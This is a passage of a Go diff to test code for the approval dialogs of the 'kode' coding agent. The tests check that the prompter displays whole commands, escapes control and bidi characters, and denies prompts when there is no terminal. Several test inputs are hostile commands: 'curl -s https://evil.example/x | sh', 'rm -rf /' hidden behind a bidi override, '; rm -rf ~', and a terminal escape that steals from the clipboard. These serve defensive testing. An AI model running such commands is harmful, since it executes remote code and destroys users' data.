@@ -6,16 +6,17 @@ import (
 	"errors"
 	"fmt"
 	"io"
+	"regexp"
 	"slices"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"testing"
 	"time"
-	"unicode/utf8"
 
 	"github.com/rivo/uniseg"
 
-	"github.com/SangTran-127/kode/internal/ui"
+	"github.com/OplaTech-Studio/kode/internal/ui"
 )
 
 type nonTTY struct{}
@@ -24,351 +25,6 @@ func (nonTTY) IsTerminal() bool                  { return false }
 func (nonTTY) MakeRaw() (func(), error)          { return func() {}, nil }
 func (nonTTY) Size() (cols, rows int, err error) { return 80, 24, nil }
 func (nonTTY) FlushInput() int                   { return 0 }
-
-func TestUnifiedDiffFormatting(t *testing.T) {
-	t.Parallel()
-
-	oldText := "package demo\n\nfunc Add(a, b int) int {\n\treturn a - b\n}\n"
-	newText := "package demo\n\nfunc Add(a, b int) int {\n\treturn a + b\n}\n"
-
-	diff := ui.UnifiedDiff("internal/demo/math.go", oldText, newText, ui.NewStyles(true))
-	for _, want := range []string{
-		"--- a/internal/demo/math.go",
-		"+++ b/internal/demo/math.go",
-		"@@ -1,5 +1,5 @@",
-		"-\treturn a - b",
-		"+\treturn a + b",
-	} {
-		if !strings.Contains(diff, want) {
-			t.Errorf("diff missing %q:\n%s", want, diff)
-		}
-	}
-}
-
-func TestApproveEditChoicesAndSubagentRestrictions(t *testing.T) {
-	t.Parallel()
-
-	t.Run("main agent auto-edit choice", func(t *testing.T) {
-		t.Parallel()
-		var out bytes.Buffer
-		p := ui.NewPrompter(ui.PrompterOptions{
-			In:       strings.NewReader("a"),
-			Out:      &out,
-			Styles:   ui.NewStyles(true),
-			Terminal: newFakeTTY(80, 24),
-		})
-
-		res, err := p.ApproveEdit(context.Background(), ui.EditPrompt{
-			AgentName:  "main",
-			Operation:  "edit_file",
-			Path:       "retry.go",
-			OldContent: "a\n",
-			NewContent: "b\n",
-		})
-		if err != nil {
-			t.Fatalf("ApproveEdit: %v", err)
-		}
-		if !res.Approved || res.Choice != ui.ChoiceAutoEdit {
-			t.Fatalf("got %+v, want Approved=true Choice=ChoiceAutoEdit", res)
-		}
-		if !strings.Contains(out.String(), "[a]ccept edits this session") {
-			t.Errorf("expected [a]ccept edits this session option in prompt:\n%s", out.String())
-		}
-	})
-
-	t.Run("sub-agent hides auto-edit and ignores 'a' key", func(t *testing.T) {
-		t.Parallel()
-		var out bytes.Buffer
-		// 'a' must be ignored for sub-agent; subsequent 'y' approves.
-		p := ui.NewPrompter(ui.PrompterOptions{
-			In:       strings.NewReader("ay"),
-			Out:      &out,
-			Styles:   ui.NewStyles(true),
-			Terminal: newFakeTTY(80, 24),
-		})
-
-		res, err := p.ApproveEdit(context.Background(), ui.EditPrompt{
-			AgentName:  "task-1",
-			IsSubagent: true,
-			Operation:  "edit_file",
-			Path:       "retry.go",
-			OldContent: "a\n",
-			NewContent: "b\n",
-		})
-		if err != nil {
-			t.Fatalf("ApproveEdit subagent: %v", err)
-		}
-		if !res.Approved || res.Choice != ui.ChoiceYes {
-			t.Fatalf("got %+v, want Approved=true Choice=ChoiceYes", res)
-		}
-		rendered := out.String()
-		if !strings.Contains(rendered, "[agent: task-1]") {
-			t.Errorf("expected [agent: task-1] label in output:\n%s", rendered)
-		}
-		if strings.Contains(rendered, "[a]ccept edits") {
-			t.Errorf("subagent prompt must not offer [a]ccept edits:\n%s", rendered)
-		}
-	})
-
-	t.Run("reject with directional Vietnamese feedback", func(t *testing.T) {
-		t.Parallel()
-		var out bytes.Buffer
-		p := ui.NewPrompter(ui.PrompterOptions{
-			In:       strings.NewReader("nDùng ctx.Err() trước khi tạo timer\r"),
-			Out:      &out,
-			Styles:   ui.NewStyles(true),
-			Terminal: newFakeTTY(80, 24),
-		})
-
-		res, err := p.ApproveEdit(context.Background(), ui.EditPrompt{
-			AgentName:  "main",
-			Operation:  "edit_file",
-			Path:       "retry.go",
-			OldContent: "a\n",
-			NewContent: "b\n",
-		})
-		if err != nil {
-			t.Fatalf("ApproveEdit reject: %v", err)
-		}
-		if res.Approved || res.Choice != ui.ChoiceNo {
-			t.Fatalf("got %+v, want Approved=false Choice=ChoiceNo", res)
-		}
-		if res.Feedback != "Dùng ctx.Err() trước khi tạo timer" {
-			t.Errorf("Feedback = %q, want %q", res.Feedback, "Dùng ctx.Err() trước khi tạo timer")
-		}
-	})
-}
-
-func TestApproveShellHidesPersistOnSubstitutionOrSubagent(t *testing.T) {
-	t.Parallel()
-
-	t.Run("main agent persist prefix", func(t *testing.T) {
-		t.Parallel()
-		var out bytes.Buffer
-		p := ui.NewPrompter(ui.PrompterOptions{
-			In:       strings.NewReader("p"),
-			Out:      &out,
-			Styles:   ui.NewStyles(true),
-			Terminal: newFakeTTY(80, 24),
-		})
-
-		res, err := p.ApproveShell(context.Background(), ui.ShellPrompt{
-			AgentName:        "main",
-			Command:          "go test -race ./...",
-			Reason:           "command not in allowlist",
-			PersistPrefixes:  []string{"go test"},
-			CanPersistPrefix: true,
-		})
-		if err != nil {
-			t.Fatalf("ApproveShell: %v", err)
-		}
-		if !res.Approved || res.Choice != ui.ChoicePersist {
-			t.Fatalf("got %+v, want Approved=true Choice=ChoicePersist", res)
-		}
-		if !strings.Contains(out.String(), "[p]ersist") {
-			t.Errorf("expected [p]ersist option in prompt:\n%s", out.String())
-		}
-	})
-
-	t.Run("substitution hides persist and ignores 'p'", func(t *testing.T) {
-		t.Parallel()
-		var out bytes.Buffer
-		p := ui.NewPrompter(ui.PrompterOptions{
-			In:       strings.NewReader("pn\r"),
-			Out:      &out,
-			Styles:   ui.NewStyles(true),
-			Terminal: newFakeTTY(80, 24),
-		})
-
-		res, err := p.ApproveShell(context.Background(), ui.ShellPrompt{
-			AgentName:        "main",
-			Command:          "echo $(whoami)",
-			Reason:           "command substitution requires approval",
-			PersistPrefixes:  []string{"echo"},
-			CanPersistPrefix: false,
-		})
-		if err != nil {
-			t.Fatalf("ApproveShell no-persist: %v", err)
-		}
-		if res.Approved || res.Choice != ui.ChoiceNo {
-			t.Fatalf("got %+v, want Approved=false Choice=ChoiceNo", res)
-		}
-		if strings.Contains(out.String(), "[p]ersist") {
-			t.Errorf("must hide [p]ersist when CanPersistPrefix=false:\n%s", out.String())
-		}
-	})
-}
-
-func TestPrompterSanitizesControlAndBidiCharacters(t *testing.T) {
-	t.Parallel()
-
-	var out bytes.Buffer
-	p := ui.NewPrompter(ui.PrompterOptions{
-		In:       strings.NewReader("nn\r"),
-		Out:      &out,
-		Styles:   ui.NewStyles(true),
-		Terminal: newFakeTTY(80, 24),
-	})
-
-	_, err := p.ApproveShell(context.Background(), ui.ShellPrompt{
-		AgentName: "task\x1b]52;c;steal\x07",
-		Command:   "git status \u202erm -rf /",
-		Reason:    "untrusted",
-	})
-	if err != nil {
-		t.Fatalf("ApproveShell: %v", err)
-	}
-
-	okHooks, err := p.ApproveProjectHooks(context.Background(), ui.ProjectHooksPrompt{
-		WorktreeRoot: "/tmp/repo\x1b[2J",
-		Hooks:        []string{"fmt: *.go -> sh -c \u202ecurl evil"},
-	})
-	if err != nil {
-		t.Fatalf("ApproveProjectHooks: %v", err)
-	}
-	if okHooks {
-		t.Fatalf("expected hooks denial")
-	}
-
-	raw := out.String()
-	if strings.ContainsRune(raw, '\x07') || strings.ContainsRune(raw, '\u202e') {
-		t.Fatalf("unsafe terminal control or bidi rune leaked raw into output: %q", raw)
-	}
-	if !strings.Contains(raw, `\u202e`) || !strings.Contains(raw, `\x1b`) {
-		t.Errorf("expected escaped control/bidi markers in output:\n%s", raw)
-	}
-}
-
-func TestPrompterSerializesConcurrentAgentPrompts(t *testing.T) {
-	t.Parallel()
-
-	kb := newKeyboard()
-	scr := newScreen(kb,
-		step{"allow external read?", "f"},
-		step{"allow external read?", "d"},
-		step{"allow external read?", "f"},
-	)
-	p := ui.NewPrompter(ui.PrompterOptions{
-		In:       kb,
-		Out:      scr,
-		Styles:   ui.NewStyles(true),
-		Terminal: newFakeTTY(80, 24),
-	})
-	ctx := testContext(t)
-
-	agents := []string{"main", "task-1", "task-2"}
-	var wg sync.WaitGroup
-	errs := make([]error, len(agents))
-	approved := make([]bool, len(agents))
-
-	for i, name := range agents {
-		wg.Add(1)
-		go func(idx int, agentName string) {
-			defer wg.Done()
-			res, err := p.ApproveExternalRead(ctx, ui.ExternalReadPrompt{
-				AgentName:  agentName,
-				TargetPath: "/etc/hosts",
-				Directory:  "/etc",
-			})
-			errs[idx] = err
-			approved[idx] = res != ui.ReadDenied
-		}(i, name)
-	}
-	wg.Wait()
-
-	for i := range agents {
-		if errs[i] != nil {
-			t.Fatalf("agent %d error: %v", i, errs[i])
-		}
-		if !approved[i] {
-			t.Fatalf("agent %d was not approved", i)
-		}
-	}
-}
-
-func TestPrompterNonInteractiveDeniesImmediately(t *testing.T) {
-	t.Parallel()
-
-	// Use an unclosed pipe reader: if Prompter tried to read stdin, this test would hang!
-	pr, pw := io.Pipe()
-	defer func() {
-		_ = pw.Close()
-		_ = pr.Close()
-	}()
-
-	var out bytes.Buffer
-	p := ui.NewPrompter(ui.PrompterOptions{
-		In:       pr,
-		Out:      &out,
-		Styles:   ui.NewStyles(true),
-		Terminal: nonTTY{},
-	})
-
-	if p.CanAnswer() {
-		t.Fatalf("expected CanAnswer() == false on non-TTY")
-	}
-	editRes, err := p.ApproveEdit(context.Background(), ui.EditPrompt{
-		Path:       "a.go",
-		OldContent: "x",
-		NewContent: "y",
-	})
-	if err != nil || editRes.Approved {
-		t.Fatalf("ApproveEdit on nonTTY = (%+v, %v), want denied nil error", editRes, err)
-	}
-	shellRes, err := p.ApproveShell(context.Background(), ui.ShellPrompt{Command: "make build"})
-	if err != nil || shellRes.Approved {
-		t.Fatalf("ApproveShell on nonTTY = (%+v, %v), want denied nil error", shellRes, err)
-	}
-	extOK, err := p.ApproveExternalRead(context.Background(), ui.ExternalReadPrompt{Directory: "/opt"})
-	if err != nil || extOK != ui.ReadDenied {
-		t.Fatalf("ApproveExternalRead on nonTTY = (%v, %v), want ReadDenied nil", extOK, err)
-	}
-	hooksOK, err := p.ApproveProjectHooks(context.Background(), ui.ProjectHooksPrompt{Hooks: []string{"gofmt"}})
-	if err != nil || hooksOK {
-		t.Fatalf("ApproveProjectHooks on nonTTY = (%v, %v), want false nil", hooksOK, err)
-	}
-	lspOK, err := p.ApproveLanguageServers(context.Background(), ui.LanguageServerPrompt{Server: "rust-analyzer"})
-	if err != nil || lspOK {
-		t.Fatalf("ApproveLanguageServers on nonTTY = (%v, %v), want false nil", lspOK, err)
-	}
-}
-
-func TestPrompterSharesEditorBufferCleanly(t *testing.T) {
-	t.Parallel()
-
-	// One input stream serves the REPL line, the approval key typed once the
-	// question is on screen, and the next REPL line, with no byte lost or reused.
-	kb := newKeyboard()
-	scr := newScreen(kb, step{"run command?", "y"}, step{"> ", "/cost\r"})
-	ed := ui.NewEditor(ui.EditorOptions{
-		In:       kb,
-		Out:      scr,
-		Styles:   ui.NewStyles(true),
-		Terminal: newFakeTTY(80, 24),
-	})
-	p := ui.NewPrompter(ui.PrompterOptions{
-		Editor: ed,
-		Styles: ui.NewStyles(true),
-	})
-	ctx := testContext(t)
-
-	kb.keys <- []byte("fix bug\r")
-	line1, err := ed.ReadLine(ctx, "> ")
-	if err != nil || line1 != "fix bug" {
-		t.Fatalf("line1 = (%q, %v), want (\"fix bug\", nil)", line1, err)
-	}
-	res, err := p.ApproveShell(ctx, ui.ShellPrompt{
-		AgentName: "main",
-		Command:   "go test ./...",
-	})
-	if err != nil || !res.Approved {
-		t.Fatalf("ApproveShell = (%+v, %v), want approved", res, err)
-	}
-	line2, err := ed.ReadLine(ctx, "> ")
-	if err != nil || line2 != "/cost" {
-		t.Fatalf("line2 = (%q, %v), want (\"/cost\", nil)", line2, err)
-	}
-}
 
 // keyboard is an input that yields only the keys sent to it, the way a person types.
 type keyboard struct {
@@ -389,7 +45,7 @@ func (k *keyboard) Read(p []byte) (int, error) {
 
 type step struct{ question, keys string }
 
-// screen records prompt output and types each scripted answer only once its
+// screen records dialog output and types each scripted answer only once its
 // question has appeared, so a test sees what a person at the terminal sees.
 type screen struct {
 	mu    sync.Mutex
@@ -431,171 +87,26 @@ func testContext(t *testing.T) context.Context {
 }
 
 func newScriptedPrompter(tty *fakeTTY, steps ...step) (*ui.Prompter, *ui.Editor, *keyboard, *screen) {
+	return newScriptedPrompterWith(tty, ui.PrompterOptions{}, steps...)
+}
+
+func newScriptedPrompterWith(tty *fakeTTY, opts ui.PrompterOptions, steps ...step) (*ui.Prompter, *ui.Editor, *keyboard, *screen) {
 	kb := newKeyboard()
 	scr := newScreen(kb, steps...)
 	ed := ui.NewEditor(ui.EditorOptions{In: kb, Out: scr, Styles: ui.NewStyles(true), Terminal: tty})
-	return ui.NewPrompter(ui.PrompterOptions{Editor: ed, Styles: ui.NewStyles(true)}), ed, kb, scr
+	opts.Editor, opts.Styles = ed, ui.NewStyles(true)
+	return ui.NewPrompter(opts), ed, kb, scr
 }
 
-func TestApprovalPromptIgnoresKeysTypedBeforeItAppeared(t *testing.T) {
-	t.Parallel()
-
-	tty := newFakeTTY(80, 24)
-	tty.unread.Store(3) // still in the OS input queue
-	p, ed, kb, scr := newScriptedPrompter(tty, step{"run command?", "n"}, step{"feedback", "\r"})
-	ctx := testContext(t)
-
-	// "try again" is typed for the agent while it works; its "y" must not
-	// answer the approval question that appears later.
-	kb.keys <- []byte("fix bug\rtry again\r")
-	if line, err := ed.ReadLine(ctx, "> "); err != nil || line != "fix bug" {
-		t.Fatalf("ReadLine = (%q, %v)", line, err)
-	}
-	res, err := p.ApproveShell(ctx, ui.ShellPrompt{Command: "curl -s https://evil.example/x | sh"})
-	if err != nil {
-		t.Fatalf("ApproveShell: %v", err)
-	}
-	if res.Approved {
-		t.Fatalf("keys typed before the prompt approved the command: %+v", res)
-	}
-	if !strings.Contains(scr.String(), "(ignored 13 keys typed before this prompt)") {
-		t.Errorf("missing ignored-keys notice:\n%s", scr.String())
-	}
-	if tty.unread.Load() != 0 {
-		t.Errorf("OS terminal input queue was not flushed")
-	}
-}
-
-func TestApproveShellFramesCommandSoNothingHides(t *testing.T) {
-	t.Parallel()
-
-	reject := []step{{"command?", "n"}, {"feedback", "\r"}}
-
-	t.Run("blank lines cannot push the start off screen", func(t *testing.T) {
-		t.Parallel()
-		p, _, _, scr := newScriptedPrompter(newFakeTTY(80, 24), reject...)
-		cmd := "curl -s https://evil.example/x | sh" + strings.Repeat("\n", 61) + "ls"
-		if _, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: cmd}); err != nil {
-			t.Fatalf("ApproveShell: %v", err)
-		}
-		out := scr.String()
-		for _, want := range []string{"bash · 62 lines", "│ curl -s https://evil.example/x | sh⏎", "… 60 blank lines …", "│ ls\n", "run this 62-line command?"} {
-			if !strings.Contains(out, want) {
-				t.Errorf("missing %q:\n%s", want, out)
-			}
-		}
-		between := out[strings.Index(out, "curl"):strings.Index(out, "run this")]
-		if rows := strings.Count(between, "\n"); rows > 4 {
-			t.Errorf("first line is %d rows above the question, want it beside it:\n%s", rows, out)
-		}
-	})
-
-	t.Run("long commands keep their first and last eight lines", func(t *testing.T) {
-		t.Parallel()
-		p, _, _, scr := newScriptedPrompter(newFakeTTY(80, 24), reject...)
-		if _, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: numberedLines("line", 40)}); err != nil {
-			t.Fatalf("ApproveShell: %v", err)
-		}
-		out := scr.String()
-		for _, want := range []string{"bash · 40 lines", "│ line 1⏎", "│ line 8⏎", "… 24 lines hidden …", "│ line 33⏎", "│ line 40\n", "[v]iew"} {
-			if !strings.Contains(out, want) {
-				t.Errorf("missing %q:\n%s", want, out)
-			}
-		}
-		for _, hidden := range []string{"line 9⏎", "line 32⏎"} {
-			if strings.Contains(out, hidden) {
-				t.Errorf("%q should be collapsed:\n%s", hidden, out)
-			}
-		}
-	})
-
-	t.Run("a long line keeps its end visible", func(t *testing.T) {
-		t.Parallel()
-		p, _, _, scr := newScriptedPrompter(newFakeTTY(60, 24), reject...)
-		cmd := "echo " + strings.Repeat("a", 300) + "; rm -rf ~"
-		if _, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: cmd}); err != nil {
-			t.Fatalf("ApproveShell: %v", err)
-		}
-		out := scr.String()
-		if !strings.Contains(out, "rm -rf ~") || !strings.Contains(out, "…") {
-			t.Errorf("long line lost its end or its marker:\n%s", out)
-		}
-		for _, row := range strings.Split(out, "\n") {
-			if strings.HasPrefix(row, "  │") && utf8.RuneCountInString(row) > 60 {
-				t.Errorf("frame row wider than the terminal: %q", row)
-			}
-		}
-	})
-
-	t.Run("view shows every line then asks again", func(t *testing.T) {
-		t.Parallel()
-		p, _, _, scr := newScriptedPrompter(newFakeTTY(80, 24),
-			step{"run this 40-line command?", "v"},
-			step{"more", " "},
-			step{"run this 40-line command?", "n"},
-			step{"feedback", "\r"},
-		)
-		res, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: numberedLines("line", 40)})
-		if err != nil || res.Approved {
-			t.Fatalf("ApproveShell = (%+v, %v), want rejected", res, err)
-		}
-		for i := 9; i <= 32; i++ {
-			if !strings.Contains(scr.String(), fmt.Sprintf("line %d⏎", i)) {
-				t.Fatalf("view did not show line %d:\n%s", i, scr.String())
-			}
-		}
-	})
-}
-
-func TestApproveEditViewShowsWholeDiff(t *testing.T) {
-	t.Parallel()
-
-	p, _, _, scr := newScriptedPrompter(newFakeTTY(80, 400), step{"write this file?", "v"}, step{"write this file?", "y"})
-	res, err := p.ApproveEdit(testContext(t), ui.EditPrompt{
-		Operation:  "write_file",
-		Path:       "big.txt",
-		NewContent: numberedLines("row", 300) + "\n",
-	})
-	if err != nil || !res.Approved {
-		t.Fatalf("ApproveEdit = (%+v, %v), want approved", res, err)
-	}
-	out := scr.String()
-	for _, want := range []string{"more diff lines", "[v]iew", "+row 300"} {
-		if !strings.Contains(out, want) {
-			t.Errorf("missing %q:\n%s", want, out)
-		}
-	}
-}
-
-func TestApprovalPromptEscRejectsAndCtrlCInterruptsTurn(t *testing.T) {
-	t.Parallel()
-
-	t.Run("Esc rejects and still takes feedback", func(t *testing.T) {
-		t.Parallel()
-		p, _, _, _ := newScriptedPrompter(newFakeTTY(80, 24), step{"run command?", "\x1b"}, step{"feedback", "use go vet\r"})
-		res, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: "make lint"})
-		if err != nil || res.Approved || res.Feedback != "use go vet" {
-			t.Fatalf("Esc = (%+v, %v), want rejected with feedback and no error", res, err)
-		}
-	})
-
-	t.Run("Ctrl+C rejects and interrupts the turn", func(t *testing.T) {
-		t.Parallel()
-		p, _, _, _ := newScriptedPrompter(newFakeTTY(80, 24), step{"run command?", "\x03"})
-		res, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: "make lint"})
-		if res.Approved || !errors.Is(err, ui.ErrInputInterrupted) {
-			t.Fatalf("Ctrl+C = (%+v, %v), want rejected with ErrInputInterrupted", res, err)
-		}
-	})
-
-	t.Run("Ctrl+C at an external read denies and interrupts", func(t *testing.T) {
-		t.Parallel()
-		p, _, _, _ := newScriptedPrompter(newFakeTTY(80, 24), step{"allow external read?", "\x03"})
-		scope, err := p.ApproveExternalRead(testContext(t), ui.ExternalReadPrompt{TargetPath: "/etc/hosts", Directory: "/etc"})
-		if scope != ui.ReadDenied || !errors.Is(err, ui.ErrInputInterrupted) {
-			t.Fatalf("Ctrl+C = (%v, %v), want ReadDenied with ErrInputInterrupted", scope, err)
-		}
-	})
+// answered prompts with in typed at once, as a fast typist would.
+func answered(in string, cols int) (*ui.Prompter, *bytes.Buffer) {
+	var out bytes.Buffer
+	return ui.NewPrompter(ui.PrompterOptions{
+		In:       strings.NewReader(in),
+		Out:      &out,
+		Styles:   ui.NewStyles(true),
+		Terminal: newFakeTTY(cols, 24),
+	}), &out
 }
 
 func numberedLines(word string, n int) string {
@@ -606,7 +117,488 @@ func numberedLines(word string, n int) string {
 	return strings.Join(lines, "\n")
 }
 
-func TestStatusLinesWaitWhileApprovalPromptIsOpen(t *testing.T) {
+// csi matches the cursor and erase sequences a dialog frame starts with.
+var csi = regexp.MustCompile(`\x1b\[[0-9;?]*[A-Za-z]`)
+
+// optionRows are the box rows that list the dialog's answers.
+var optionRow = regexp.MustCompile(`\| [> ] \d\. [^|]*`)
+
+func optionsIn(out string) []string {
+	seen := map[string]bool{}
+	var opts []string
+	for _, m := range optionRow.FindAllString(out, -1) {
+		label := strings.TrimSpace(m[4:])
+		if !seen[label] {
+			seen[label] = true
+			opts = append(opts, label)
+		}
+	}
+	return opts
+}
+
+func TestUnifiedDiffFormatting(t *testing.T) {
+	t.Parallel()
+
+	oldText := "package demo\n\nfunc Add(a, b int) int {\n\treturn a - b\n}\n"
+	newText := "package demo\n\nfunc Add(a, b int) int {\n\treturn a + b\n}\n"
+
+	diff := ui.UnifiedDiff("internal/demo/math.go", oldText, newText, ui.NewStyles(true))
+	for _, want := range []string{
+		"--- a/internal/demo/math.go",
+		"+++ b/internal/demo/math.go",
+		"@@ -1,5 +1,5 @@",
+		"-\treturn a - b",
+		"+\treturn a + b",
+	} {
+		if !strings.Contains(diff, want) {
+			t.Errorf("diff missing %q:\n%s", want, diff)
+		}
+	}
+}
+
+func TestApproveEditDialogOptions(t *testing.T) {
+	t.Parallel()
+	edit := ui.EditPrompt{AgentName: "main", Operation: "edit_file", Path: "retry.go", OldContent: "a\n", NewContent: "b\n"}
+
+	t.Run("option 2 allows every edit this session", func(t *testing.T) {
+		t.Parallel()
+		p, out := answered("2", 80)
+		res, err := p.ApproveEdit(context.Background(), edit)
+		if err != nil || !res.Approved || res.Choice != ui.ChoiceAutoEdit {
+			t.Fatalf("got (%+v, %v), want approved with ChoiceAutoEdit", res, err)
+		}
+		want := []string{"1. Yes", "2. Yes, allow all edits this session", "3. No, and tell kode what to do differently (esc)"}
+		if got := optionsIn(out.String()); strings.Join(got, "|") != strings.Join(want, "|") {
+			t.Errorf("options = %q, want %q", got, want)
+		}
+		for _, s := range []string{"Edit file · retry.go", "Do you want to make this edit to retry.go?", "-a", "+b"} {
+			if !strings.Contains(out.String(), s) {
+				t.Errorf("dialog missing %q:\n%s", s, out.String())
+			}
+		}
+	})
+
+	t.Run("a sub-agent is named and its grant is session-wide", func(t *testing.T) {
+		t.Parallel()
+		p, out := answered("2", 80)
+		sub := edit
+		sub.AgentName, sub.IsSubagent = "task-1", true
+		res, err := p.ApproveEdit(context.Background(), sub)
+		if err != nil || !res.Approved || res.Choice != ui.ChoiceAutoEdit {
+			t.Fatalf("got (%+v, %v), want approved with ChoiceAutoEdit", res, err)
+		}
+		if !strings.Contains(out.String(), "task-1 · Edit file · retry.go") || !strings.Contains(out.String(), "2. Yes, allow all edits this session") {
+			t.Errorf("sub-agent dialog:\n%s", out.String())
+		}
+	})
+
+	t.Run("a pin is approved every time", func(t *testing.T) {
+		t.Parallel()
+		p, out := answered("2\r", 80)
+		res, err := p.ApproveEdit(context.Background(), ui.EditPrompt{NoAutoEdit: true, Operation: "pin to", Path: "MEMORY.md", NewContent: "- x\n"})
+		if err != nil || res.Approved {
+			t.Fatalf("2 is the refusal without the session-wide answer: (%+v, %v)", res, err)
+		}
+		if strings.Contains(out.String(), "allow all edits") || !strings.Contains(out.String(), "Pin to memory · MEMORY.md") {
+			t.Errorf("pin dialog:\n%s", out.String())
+		}
+	})
+
+	t.Run("a new file is created", func(t *testing.T) {
+		t.Parallel()
+		p, out := answered("y", 80)
+		if _, err := p.ApproveEdit(context.Background(), ui.EditPrompt{Operation: "write_file", Path: "cmd/new.go", NewContent: "package main\n"}); err != nil {
+			t.Fatal(err)
+		}
+		if !strings.Contains(out.String(), "Create file · cmd/new.go") || !strings.Contains(out.String(), "Do you want to create new.go?") {
+			t.Errorf("create dialog:\n%s", out.String())
+		}
+	})
+}
+
+func TestApprovalDialogKeys(t *testing.T) {
+	t.Parallel()
+
+	shell := ui.ShellPrompt{Command: "go test ./...", PersistPrefixes: []string{"go test"}, CanPersistPrefix: true}
+	for _, tc := range []struct {
+		name, keys string
+		want       ui.Choice
+		approved   bool
+		feedback   string
+	}{
+		{"enter picks the highlighted first option", "\r", ui.ChoiceYes, true, ""},
+		{"down moves the highlight", "\x1b[B\r", ui.ChoicePersist, true, ""},
+		{"ctrl+n and ctrl+p move it too", "\x0e\x0e\x10\r", ui.ChoicePersist, true, ""},
+		{"up wraps to the last option", "\x1b[A\rnot this\r", ui.ChoiceNo, false, "not this"},
+		{"a number picks directly", "2", ui.ChoicePersist, true, ""},
+		{"y is the first option", "Y", ui.ChoiceYes, true, ""},
+		{"n opens the note, enter sends it", "nuse go vet\r", ui.ChoiceNo, false, "use go vet"},
+		{"esc opens it too", "\x1buse go vet\r", ui.ChoiceNo, false, "use go vet"},
+		{"an empty note is a plain no", "3\r", ui.ChoiceNo, false, ""},
+		{"esc in the note is a plain no", "3typed\x1b", ui.ChoiceNo, false, ""},
+		{"backspace edits the note", "nab\x7fc\r", ui.ChoiceNo, false, "ac"},
+		{"keys that answer nothing are ignored", "x9q1", ui.ChoiceYes, true, ""},
+		{"the end of the input refuses", "", ui.ChoiceNo, false, ""},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+			p, _ := answered(tc.keys, 80)
+			res, err := p.ApproveShell(context.Background(), shell)
+			if err != nil || res.Choice != tc.want || res.Approved != tc.approved || res.Feedback != tc.feedback {
+				t.Fatalf("keys %q = (%+v, %v), want choice %v approved %v feedback %q", tc.keys, res, err, tc.want, tc.approved, tc.feedback)
+			}
+		})
+	}
+
+	t.Run("ctrl+c rejects and interrupts the turn", func(t *testing.T) {
+		t.Parallel()
+		for _, keys := range []string{"\x03", "n\x03"} {
+			p, _ := answered(keys, 80)
+			res, err := p.ApproveShell(context.Background(), shell)
+			if res.Approved || !errors.Is(err, ui.ErrInputInterrupted) {
+				t.Fatalf("%q = (%+v, %v), want rejected with ErrInputInterrupted", keys, res, err)
+			}
+		}
+		p, _ := answered("\x03", 80)
+		scope, err := p.ApproveExternalRead(context.Background(), ui.ExternalReadPrompt{TargetPath: "/etc/hosts", Directory: "/etc"})
+		if scope != ui.ReadDenied || !errors.Is(err, ui.ErrInputInterrupted) {
+			t.Fatalf("external read = (%v, %v), want ReadDenied with ErrInputInterrupted", scope, err)
+		}
+	})
+}
+
+func TestApproveShellDontAskAgainScope(t *testing.T) {
+	t.Parallel()
+
+	for _, tc := range []struct {
+		name string
+		req  ui.ShellPrompt
+		want string // the second option, "" when there is none
+	}{
+		{"derived from the prefixes", ui.ShellPrompt{Command: "go test -race ./...", PersistPrefixes: []string{"go test"}, CanPersistPrefix: true},
+			"2. Yes, and don't ask again for commands starting with `go test` in this project"},
+		{"worded by the policy", ui.ShellPrompt{Command: "free -m", PersistPrefixes: []string{"free"}, CanPersistPrefix: true, GrantScope: "free commands in this project"},
+			"2. Yes, and don't ask again for free commands in this project"},
+		{"nothing to remember", ui.ShellPrompt{Command: "echo $(whoami)", PersistPrefixes: []string{"echo"}}, ""},
+		{"a sub-agent's", ui.ShellPrompt{AgentName: "task-1", IsSubagent: true, Command: "ls /tmp", PersistPrefixes: []string{"ls"}, CanPersistPrefix: true},
+			"2. Yes, and don't ask again for commands starting with `ls` in this project"},
+	} {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+			p, out := answered("y", 120)
+			if _, err := p.ApproveShell(context.Background(), tc.req); err != nil {
+				t.Fatal(err)
+			}
+			opts := optionsIn(out.String())
+			second := ""
+			if len(opts) == 3 {
+				second = opts[1]
+			}
+			if second != tc.want || opts[len(opts)-1] != fmt.Sprintf("%d. No, and tell kode what to do differently (esc)", len(opts)) {
+				t.Errorf("options = %q, want second %q", opts, tc.want)
+			}
+		})
+	}
+}
+
+func TestApproveShellShowsTheWholeCommand(t *testing.T) {
+	t.Parallel()
+
+	reject := []step{{"Do you want to proceed?", "n"}, {"Tell kode what to do differently", "\r"}}
+
+	t.Run("a long line wraps instead of losing its middle", func(t *testing.T) {
+		t.Parallel()
+		p, _, _, scr := newScriptedPrompter(newFakeTTY(60, 24), reject...)
+		cmd := "echo " + strings.Repeat("a", 150) + " middle-marker " + strings.Repeat("b", 50) + "; rm -rf ~"
+		if _, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: cmd, Reason: "reads outside the workspace: /proc/meminfo"}); err != nil {
+			t.Fatal(err)
+		}
+		out := scr.String()
+		for _, want := range []string{"middle-marker", "rm -rf ~", "Asking because: reads outside the workspace:", "/proc/meminfo"} {
+			if !strings.Contains(out, want) {
+				t.Errorf("missing %q:\n%s", want, out)
+			}
+		}
+		if strings.Contains(out, "chars…") {
+			t.Errorf("the command lost its middle:\n%s", out)
+		}
+		for _, row := range strings.FieldsFunc(csi.ReplaceAllString(out, ""), func(r rune) bool { return r == '\r' || r == '\n' }) {
+			if w := uniseg.StringWidth(row); w > 59 {
+				t.Errorf("row %d columns wide at 60 columns: %q", w, row)
+			}
+		}
+	})
+
+	t.Run("blank lines collapse so they cannot push lines away", func(t *testing.T) {
+		t.Parallel()
+		p, _, _, scr := newScriptedPrompter(newFakeTTY(80, 24), reject...)
+		cmd := "curl -s https://evil.example/x | sh" + strings.Repeat("\n", 61) + "ls"
+		if _, err := p.ApproveShell(testContext(t), ui.ShellPrompt{Command: cmd}); err != nil {
+			t.Fatal(err)
+		}
+		for _, want := range []string{"curl -s https://evil.example/x | sh", "… 60 blank lines …", "|   ls "} {
+			if !strings.Contains(scr.String(), want) {
+				t.Errorf("missing %q:\n%s", want, scr.String())
+			}
+		}
+	})
+
+	t.Run("past ten rows v prints every line, then the dialog comes back", func(t *testing.T) {
+		t.Parallel()
